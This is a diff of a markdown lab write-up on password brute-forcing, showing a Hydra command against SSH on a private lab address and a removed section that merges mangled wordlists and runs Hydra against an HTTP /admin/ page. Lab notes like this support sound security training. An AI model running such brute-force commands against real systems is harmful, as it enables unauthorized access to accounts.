@@ -101,15 +101,6 @@ hydra -l samwise.gamgee -P samwise_mangled.txt 10.0.5.21 ssh
 login: <username>  password: <password>
 ```
 
-**Combined Lists**
-
-When per-user lists were not enough, I combined them:
-
-```bash
-cat frodo_mangled.txt bilbo_mangled.txt pippin_mangled.txt samwise_mangled.txt | sort -u > all_mangled.txt
-hydra -l frodo -P all_mangled.txt 10.0.5.21 http-get /admin/
-```
-
 ### Medusa / Ncrack (Notes)
 
 I primarily used **Hydra** for this lab, but also noted:
